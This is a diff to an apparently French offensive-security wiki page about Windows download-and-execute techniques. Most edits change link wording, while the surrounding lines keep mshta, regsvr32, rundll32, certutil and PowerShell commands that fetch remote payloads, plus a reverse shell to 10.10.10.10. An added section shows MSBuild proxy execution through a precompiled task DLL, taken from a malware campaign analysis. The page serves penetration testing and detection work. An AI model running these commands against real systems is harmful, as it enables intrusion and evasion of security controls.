@@ -112,7 +112,7 @@ Charge utile écrite sur le disque : **NON** (_du moins, rien que j’aie pu tro
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 ```
 
-Processus effectuant l’appel réseau : **svchost.exe**\
+Processus effectuant un appel réseau : **svchost.exe**\
 Charge utile écrite sur le disque : **cache local du client WebDAV**.<sup>[[5]](#references)</sup>
 
 **En une ligne :**
@@ -125,7 +125,7 @@ $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $c
 
 ## Mshta
 
-- [Par ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [D’ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 mshta vbscript:Close(Execute("GetObject(""script:http://webserver/payload.sct"")"))
@@ -205,7 +205,7 @@ Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given
 
 [**Exemple de DLL « Hello World »**](https://github.com/carterjones/hello-world-dll)
 
-- [Par ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [D’ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 rundll32 \\webdavserver\folder\payload.dll,entrypoint
@@ -242,7 +242,7 @@ rundll32.exe javascript:"\..\mshtml, RunHTMLApplication ";x=new%20ActiveXObject(
 
 ## Regsvr32
 
-- [Par ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [D’ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 ```bash
 regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
@@ -310,7 +310,7 @@ run
 
 ## Certutil
 
-- [À partir d’ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [D’ici](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
 
 Télécharger une B64dll, la décoder et l’exécuter.<sup>[[5]](#references)</sup>
 
@@ -421,6 +421,32 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 **Non détecté**
 
 Un projet C# malveillant peut également exécuter une [cible MSBuild au moment de la conception à l’ouverture dans Visual Studio](../../desktop-application-security/visual-studio-project-msbuild-execution.md), avant que quiconque n’invoque explicitement `MSBuild.exe` ou ne compile le projet.<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>Tâches .NET précompilées
+
+Au lieu d’intégrer du code C# en ligne dans le projet, inscrivez une **DLL de tâche précompilée** avec `UsingTask`.<sup>[[29]](#references)</sup> La classe référencée doit implémenter `Microsoft.Build.Framework.ITask`, généralement en dérivant de `Microsoft.Build.Utilities.Task` et en redéfinissant `Execute()`. Une DLL .NET quelconque ne suffit pas.<sup>[[30]](#references)</sup>
+
+Netskope a documenté le fichier de projet suivant (`NovosUpdater.csproj`), avec un exécutable MSBuild .NET Framework renommé et signé par Microsoft (`NovosUpdater.exe`), ainsi que sa DLL de tâche, dans un répertoire accessible en écriture par l’utilisateur. La cible appelle la tâche adossée à la DLL sans bloc `CodeTaskFactory` en ligne.<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+L’appel documenté utilise l’exécutable MSBuild renommé :<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**Chargement de l’assembly :** un `AssemblyFile` relatif est résolu par rapport au répertoire du fichier projet ou du fichier targets qui déclare `UsingTask`, **et non par rapport au répertoire courant du shell**. La déclaration ne charge pas à elle seule l’assembly. MSBuild le charge lorsque la tâche est utilisée pour la première fois.<sup>[[29]](#references)</sup>
+
+**Environnement d’exécution et architecture :** `Runtime="CLR4"` nécessite MSBuild pour .NET Framework. La version .NET de MSBuild utilisée par `dotnet build` ne peut pas exécuter les tâches `CLR4`. Si le moteur en cours d’exécution ne satisfait pas aux exigences relatives à l’environnement d’exécution ou à l’architecture, MSBuild peut utiliser un processus hôte de tâches distinct au lieu d’exécuter la tâche dans le processus principal.<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
@@ -585,5 +611,8 @@ WinPWN](https://github.com/SecureThisShit/WinPwn) Console PS avec quelques modul
 - [26] [Wiki Empire](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Wiki Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
 - [28] [Unit 42 - La campagne Blinder Tunnel cible les infrastructures irakiennes](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - Élément UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - Écrire des tâches pour MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - Au cœur de la nouvelle chaîne de PavinLoader](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
